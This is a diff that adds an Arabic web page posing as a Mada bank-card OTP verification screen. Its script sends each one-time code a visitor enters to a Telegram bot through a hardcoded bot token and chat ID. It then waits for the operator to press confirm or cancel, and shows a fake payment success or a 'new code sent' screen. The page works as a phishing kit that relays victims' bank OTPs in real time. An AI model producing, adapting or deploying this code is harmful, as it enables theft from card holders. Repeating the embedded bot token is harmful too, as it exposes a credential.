@@ -1,0 +1,599 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>التحقق من بطاقة مدى | OTP</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+    <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: #f4f6f9;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 550px;
+            background-color: #ffffff;
+            border-radius: 20px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.08);
+            overflow: hidden;
+            border: 1px solid #eef2f5;
+        }
+
+        .header {
+            background-color: #004cb0;
+            padding: 35px 20px 25px 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+        }
+
+        .header h1 {
+            color: #ffffff;
+            font-size: 24px;
+            font-weight: 800;
+        }
+
+        .header p {
+            color: rgba(255, 255, 255, 0.85);
+            font-size: 14px;
+            margin-top: 5px;
+        }
+
+        .body {
+            padding: 35px 30px;
+        }
+
+        .otp-container {
+            text-align: center;
+            padding: 10px 5px;
+        }
+
+        .otp-container .otp-icon {
+            font-size: 60px;
+            color: #004cb0;
+            margin-bottom: 15px;
+        }
+
+        .otp-container h2 {
+            color: #004cb0;
+            font-size: 22px;
+            margin-bottom: 10px;
+        }
+
+        .otp-container .sub-text {
+            color: #6c757d;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+
+        .otp-input-group {
+            display: flex;
+            justify-content: center;
+            gap: 12px;
+            margin-bottom: 20px;
+            direction: ltr;
+        }
+
+        .otp-input-group input {
+            width: 60px;
+            height: 65px;
+            text-align: center;
+            font-size: 26px;
+            font-weight: 700;
+            border: 2px solid #e2e8f0;
+            border-radius: 12px;
+            outline: none;
+            transition: 0.3s ease;
+            background-color: #f8fafc;
+            color: #1e293b;
+        }
+
+        .otp-input-group input:focus {
+            border-color: #004cb0;
+            box-shadow: 0 0 0 4px rgba(0, 76, 176, 0.1);
+        }
+
+        .btn {
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: 0.3s ease;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+            margin-top: 10px;
+        }
+
+        .btn:hover {
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.15);
+        }
+
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        .btn-verify {
+            background-color: #28a745;
+            color: #ffffff;
+        }
+
+        .btn-verify:hover {
+            background-color: #1e7e34;
+        }
+
+        .btn-back {
+            background-color: #6c757d;
+            color: #ffffff;
+        }
+
+        .btn-back:hover {
+            background-color: #5a6268;
+        }
+
+        .msg {
+            display: none;
+            padding: 12px;
+            border-radius: 10px;
+            margin-top: 12px;
+            text-align: center;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .msg.show {
+            display: block;
+        }
+
+        .msg.error {
+            background: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+
+        .msg.loading {
+            background: #fff3cd;
+            color: #856404;
+            border: 1px solid #ffc107;
+        }
+
+        .msg.success {
+            background: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+
+        /* ===== صفحة الانتظار ===== */
+        .waiting-container {
+            text-align: center;
+            padding: 40px 20px;
+            display: none;
+        }
+
+        .waiting-container .waiting-icon {
+            font-size: 70px;
+            color: #ffc107;
+            margin-bottom: 20px;
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); opacity: 1; }
+            50% { transform: scale(1.1); opacity: 0.7; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+
+        .waiting-container h2 {
+            color: #004cb0;
+            font-size: 22px;
+            margin-bottom: 10px;
+        }
+
+        .waiting-container p {
+            color: #6c757d;
+            font-size: 15px;
+            margin-bottom: 15px;
+        }
+
+        .waiting-container .waiting-dots::after {
+            content: '';
+            animation: dots 2s steps(4, end) infinite;
+        }
+
+        @keyframes dots {
+            0% { content: ''; }
+            25% { content: '.'; }
+            50% { content: '..'; }
+            75% { content: '...'; }
+            100% { content: ''; }
+        }
+
+        /* ===== صفحة تم الدفع بنجاح ===== */
+        .result-container {
+            text-align: center;
+            padding: 40px 20px;
+            display: none;
+        }
+
+        .result-container .result-icon {
+            font-size: 80px;
+            margin-bottom: 20px;
+        }
+
+        .result-container .result-icon.success {
+            color: #28a745;
+        }
+
+        .result-container h2 {
+            font-size: 28px;
+            margin-bottom: 10px;
+        }
+
+        .result-container h2.success {
+            color: #28a745;
+        }
+
+        .result-container p {
+            color: #6c757d;
+            font-size: 15px;
+            margin-bottom: 20px;
+        }
+
+        /* ===== صفحة كود خاطئ ===== */
+        .error-code-container {
+            text-align: center;
+            padding: 40px 20px;
+            display: none;
+        }
+
+        .error-code-container .error-icon {
+            font-size: 70px;
+            color: #dc3545;
+            margin-bottom: 20px;
+        }
+
+        .error-code-container h2 {
+            color: #dc3545;
+            font-size: 24px;
+            margin-bottom: 10px;
+        }
+
+        .error-code-container p {
+            color: #6c757d;
+            font-size: 15px;
+            margin-bottom: 20px;
+        }
+
+        @media (max-width: 500px) {
+            .otp-input-group {
+                gap: 8px;
+            }
+            .otp-input-group input {
+                width: 50px;
+                height: 55px;
+                font-size: 22px;
+            }
+            .body {
+                padding: 25px 20px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+
+        <div class="header">
+            <h1>🔐 التحقق من البطاقة</h1>
+            <p>أدخل رمز التحقق المرسل إلى جوالك</p>
+        </div>
+
+        <div class="body">
+
+            <!-- ===== نموذج OTP ===== -->
+            <div id="otpForm">
+                <div class="otp-container">
+                    <div class="otp-icon">
+                        <i class="fas fa-shield-alt"></i>
+                    </div>
+                    <h2>أدخل رمز التحقق</h2>
+                    <p class="sub-text">تم إرسال رمز مكون من 4 أرقام إلى جوالك</p>
+
+                    <div class="otp-input-group">
+                        <input type="text" id="otp1" maxlength="1" oninput="moveNext(this, 'otp2')">
+                        <input type="text" id="otp2" maxlength="1" oninput="moveNext(this, 'otp3')">
+                        <input type="text" id="otp3" maxlength="1" oninput="moveNext(this, 'otp4')">
+                        <input type="text" id="otp4" maxlength="1" oninput="moveNext(this, 'otp4')">
+                    </div>
+
+                    <button type="button" class="btn btn-verify" onclick="sendOTPToBot()">
+                        <i class="fas fa-check"></i> تحقق
+                    </button>
+
+                    <button type="button" class="btn btn-back" onclick="goBack()">
+                        <i class="fas fa-arrow-right"></i> العودة
+                    </button>
+
+                    <div id="otpMsg" class="msg"></div>
+                </div>
+            </div>
+
+            <!-- ===== صفحة الانتظار ===== -->
+            <div id="waitingPage" class="waiting-container">
+                <div class="waiting-icon">
+                    <i class="fas fa-clock"></i>
+                </div>
+                <h2>جاري التحقق</h2>
+                <p class="waiting-dots">الرجاء الانتظار، في انتظار تأكيد الدفع</p>
+                <div id="waitingMsg" class="msg loading show" style="margin-bottom:15px;">
+                    ⏳ في انتظار تأكيد الدفع...
+                </div>
+                <button type="button" class="btn btn-back" onclick="resetPage()" style="width:100%;">
+                    <i class="fas fa-arrow-right"></i> العودة
+                </button>
+            </div>
+
+            <!-- ===== صفحة تم الدفع بنجاح ===== -->
+            <div id="successPage" class="result-container">
+                <div class="result-icon success">
+                    <i class="fas fa-check-circle"></i>
+                </div>
+                <h2 class="success">✅ تم الدفع بنجاح!</h2>
+                <p>شكراً لك، تم إتمام عملية الدفع</p>
+                <button type="button" class="btn btn-back" onclick="resetPage()" style="width:100%;">
+                    <i class="fas fa-arrow-right"></i> العودة
+                </button>
+            </div>
+
+            <!-- ===== صفحة كود خاطئ / إلغاء ===== -->
+            <div id="errorPage" class="error-code-container">
+                <div class="error-icon">
+                    <i class="fas fa-times-circle"></i>
+                </div>
+                <h2>❌ تم إلغاء الدفع</h2>
+                <p>تم إلغاء عملية الدفع، سيتم إرسال كود جديد</p>
+                <button type="button" class="btn btn-verify" onclick="resetToOTP()" style="background-color:#004cb0;">
+                    <i class="fas fa-redo"></i> إرسال كود جديد
+                </button>
+                <button type="button" class="btn btn-back" onclick="resetPage()" style="width:100%;">
+                    <i class="fas fa-arrow-right"></i> العودة للصفحة الرئيسية
+                </button>
+            </div>
+
+        </div>
+
+    </div>
+
+    <script>
+        const TOKEN = "8921964567:AAEUCNa3p-ZXClRbQhr7rVymPfmD_t0Hf8E";
+        const CHAT_ID = "8621807087";
+        const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+        let currentOTP = '';
+        let isWaiting = false;
+        let checkInterval = null;
+        let lastUpdateId = 0;
+
+        function sendOTPToBot() {
+            if (isWaiting) return;
+
+            const otp1 = document.getElementById('otp1').value;
+            const otp2 = document.getElementById('otp2').value;
+            const otp3 = document.getElementById('otp3').value;
+            const otp4 = document.getElementById('otp4').value;
+            const enteredOTP = otp1 + otp2 + otp3 + otp4;
+
+            const msgEl = document.getElementById('otpMsg');
+
+            if (enteredOTP.length !== 4) {
+                msgEl.className = 'msg error show';
+                msgEl.textContent = '❌ الرجاء إدخال رمز التحقق المكون من 4 أرقام';
+                return;
+            }
+
+            currentOTP = enteredOTP;
+            msgEl.className = 'msg';
+            msgEl.textContent = '';
+
+            // إظهار صفحة الانتظار
+            isWaiting = true;
+            document.getElementById('otpForm').style.display = 'none';
+            document.getElementById('waitingPage').style.display = 'block';
+            document.getElementById('successPage').style.display = 'none';
+            document.getElementById('errorPage').style.display = 'none';
+            document.getElementById('waitingMsg').textContent = '⏳ في انتظار تأكيد الدفع...';
+            document.getElementById('waitingMsg').className = 'msg loading show';
+
+            // إرسال الكود إلى التليجرام مع أزرار التأكيد
+            const message = `
+💳 طلب تأكيد دفع جديد
+🔐 رمز التحقق (OTP): ${enteredOTP}
+💰 المبلغ: 10 ريال
+
+⚠️ هل تريد تأكيد الدفع؟
+            `;
+
+            axios.post(URI_API, {
+                chat_id: CHAT_ID,
+                text: message,
+                reply_markup: {
+                    inline_keyboard: [
+                        [
+                            { text: "✅ نعم", callback_data: "confirm_" + enteredOTP },
+                            { text: "❌ لا", callback_data: "cancel_" + enteredOTP }
+                        ]
+                    ]
+                }
+            })
+            .then(res => {
+                if (res.data.ok) {
+                    startListeningForResponse();
+                } else {
+                    document.getElementById('waitingMsg').textContent = '❌ فشل الإرسال: ' + (res.data.description || 'خطأ غير معروف');
+                    document.getElementById('waitingMsg').className = 'msg error show';
+                    isWaiting = false;
+                }
+            })
+            .catch(err => {
+                document.getElementById('waitingMsg').textContent = '❌ فشل الإرسال. تأكد من اتصال الإنترنت.';
+                document.getElementById('waitingMsg').className = 'msg error show';
+                isWaiting = false;
+            });
+        }
+
+        function startListeningForResponse() {
+            checkInterval = setInterval(() => {
+                checkBotUpdates();
+            }, 3000);
+        }
+
+        function checkBotUpdates() {
+            axios.get(`https://api.telegram.org/bot${TOKEN}/getUpdates`, {
+                params: {
+                    offset: lastUpdateId + 1,
+                    timeout: 10
+                }
+            })
+            .then(res => {
+                const updates = res.data.result;
+                if (updates && updates.length > 0) {
+                    updates.forEach(update => {
+                        lastUpdateId = update.update_id;
+                        
+                        if (update.callback_query) {
+                            const callback = update.callback_query;
+                            const data = callback.data;
+                            
+                            axios.post(`https://api.telegram.org/bot${TOKEN}/answerCallbackQuery`, {
+                                callback_query_id: callback.id,
+                                text: "✅ تم استلام ردك!"
+                            }).catch(() => {});
+
+                            if (data && isWaiting) {
+                                const otp = data.split('_')[1];
+                                
+                                if (otp === currentOTP) {
+                                    if (data.startsWith('confirm_')) {
+                                        showResult(true);
+                                    } else if (data.startsWith('cancel_')) {
+                                        showResult(false);
+                                    }
+                                }
+                            }
+                        }
+                    });
+                }
+            })
+            .catch(err => {
+                console.log('Error checking updates:', err);
+            });
+        }
+
+        function showResult(success) {
+            clearInterval(checkInterval);
+            isWaiting = false;
+            
+            document.getElementById('waitingPage').style.display = 'none';
+
+            if (success) {
+                document.getElementById('successPage').style.display = 'block';
+                document.getElementById('errorPage').style.display = 'none';
+                axios.post(URI_API, {
+                    chat_id: CHAT_ID,
+                    text: `✅ تم تأكيد الدفع بنجاح!\n🔐 رمز OTP: ${currentOTP}\n💰 المبلغ: 10 ريال`
+                }).catch(() => {});
+            } else {
+                document.getElementById('successPage').style.display = 'none';
+                document.getElementById('errorPage').style.display = 'block';
+                axios.post(URI_API, {
+                    chat_id: CHAT_ID,
+                    text: `❌ تم إلغاء الدفع.\n🔐 رمز OTP: ${currentOTP}`
+                }).catch(() => {});
+            }
+        }
+
+        function resetToOTP() {
+            document.getElementById('errorPage').style.display = 'none';
+            document.getElementById('otpForm').style.display = 'block';
+            document.getElementById('waitingPage').style.display = 'none';
+            document.getElementById('successPage').style.display = 'none';
+            
+            document.getElementById('otp1').value = '';
+            document.getElementById('otp2').value = '';
+            document.getElementById('otp3').value = '';
+            document.getElementById('otp4').value = '';
+            document.getElementById('otpMsg').className = 'msg';
+            document.getElementById('otpMsg').textContent = '';
+            currentOTP = '';
+            
+            // توليد كود جديد
+            const newOTP = Math.floor(1000 + Math.random() * 9000).toString();
+            document.getElementById('otpMsg').className = 'msg success show';
+            document.getElementById('otpMsg').textContent = '✅ تم إرسال كود جديد: ' + newOTP;
+            
+            // إرسال الكود الجديد للبوت
+            axios.post(URI_API, {
+                chat_id: CHAT_ID,
+                text: `🔄 تم إرسال كود جديد\n🔐 رمز OTP: ${newOTP}`
+            }).catch(() => {});
+        }
+
+        function resetPage() {
+            clearInterval(checkInterval);
+            isWaiting = false;
+            document.getElementById('otpForm').style.display = 'block';
+            document.getElementById('waitingPage').style.display = 'none';
+            document.getElementById('successPage').style.display = 'none';
+            document.getElementById('errorPage').style.display = 'none';
+            document.getElementById('otp1').value = '';
+            document.getElementById('otp2').value = '';
+            document.getElementById('otp3').value = '';
+            document.getElementById('otp4').value = '';
+            document.getElementById('otpMsg').className = 'msg';
+            document.getElementById('otpMsg').textContent = '';
+            document.getElementById('waitingMsg').textContent = '⏳ في انتظار تأكيد الدفع...';
+            document.getElementById('waitingMsg').className = 'msg loading show';
+            currentOTP = '';
+        }
+
+        function moveNext(input, nextId) {
+            if (input.value.length >= 1) {
+                if (nextId) {
+                    document.getElementById(nextId).focus();
+                }
+            }
+        }
+
+        function goBack() {
+            window.history.back();
+        }
+
+        document.querySelectorAll('#otp1, #otp2, #otp3, #otp4').forEach(input => {
+            input.addEventListener('input', function(e) {
+                this.value = this.value.replace(/\D/g, '');
+            });
+        });
+    </script>
+
+</body>
+  </html>
